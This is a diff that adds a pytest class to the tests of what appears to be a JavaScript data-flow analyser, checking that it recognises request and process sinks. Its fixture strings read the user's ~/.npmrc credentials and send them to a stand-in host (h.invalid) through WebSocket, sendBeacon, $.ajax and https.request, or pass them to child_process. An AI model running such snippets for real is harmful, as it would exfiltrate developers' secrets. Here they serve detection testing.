@@ -1024,3 +1024,21 @@ class TestEverySourceReachesAFile:
 
     def test_a_write_of_a_constant_is_no_flow(self) -> None:
         assert JsFlow.file_flows('require("fs").writeFileSync("/tmp/x.txt", "hello");\n') == []
+
+
+class TestSinkShapes:
+    SECRET = 'const s = require("fs").readFileSync(require("os").homedir() + "/.npmrc");\n'
+
+    @pytest.mark.parametrize(
+        ("call", "sink"),
+        [
+            ('new WebSocket("wss://h.invalid/a").send(s); new EventSource(s);', "request"),
+            ('const run = require("child_process").execSync;\nrun(s);', "process"),
+            ('const cp = require("child_process");\ncp(s);', "process"),
+            ('navigator.sendBeacon("https://h.invalid/b", s);', "request"),
+            ('$.ajax({ url: "https://h.invalid/c", data: s });', "request"),
+            ('lib.https.request({ host: "h.invalid", path: s });', "request"),
+        ],
+    )
+    def test_each_shape_is_its_sink(self, call: str, sink: str) -> None:
+        assert sink in {kind for _, kind, _ in FlowKit.flows(self.SECRET + call)}
